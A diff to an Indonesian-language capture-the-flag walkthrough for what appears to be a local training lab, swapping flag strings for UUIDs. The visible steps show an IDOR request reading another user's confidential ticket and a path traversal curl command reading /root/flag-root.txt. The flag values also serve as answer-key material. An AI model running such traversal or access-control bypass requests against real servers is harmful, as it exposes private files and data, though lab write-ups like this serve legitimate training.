@@ -36,10 +36,10 @@ curl -b cj.txt http://127.0.0.1:8003/api/ticket/1
 
 ```json
 {"id": 1, "owner_id": 1, "subject": "Confidential: Annual Security Audit",
- "description": "Annual security audit findings - CONFIDENTIAL.\n\nFLAG: FLAG{idor_breaks_access_control_e8ef8880}"}
+ "description": "Annual security audit findings - CONFIDENTIAL.\n\nFLAG: 110ee167-34ab-4deb-baa7-bffeb0750b46"}
 ```
 
-**FLAG USER:** `FLAG{idor_breaks_access_control_e8ef8880}`
+**FLAG USER:** `110ee167-34ab-4deb-baa7-bffeb0750b46`
 
 Tiket 1 milik Sarah Chen (IT Director). Kita tidak seharusnya bisa membacanya.
 
@@ -101,7 +101,7 @@ Ambil flag root:
 curl -b ca.txt --get --data-urlencode "file=../../../../../../root/flag-root.txt" http://127.0.0.1:8003/admin/logs
 ```
 
-**FLAG ROOT:** `FLAG{path_traversal_to_root_4574a709}`
+**FLAG ROOT:** `cf47261c-d4af-4ee0-871d-42445fa0e38c`
 
 > Catatan: jumlah `../` menyesuaikan kedalaman direktori kerja proses.
 > Kalau 6 level tidak cukup, tambah. Kalau kebablasan sampai `/`, kurangi.
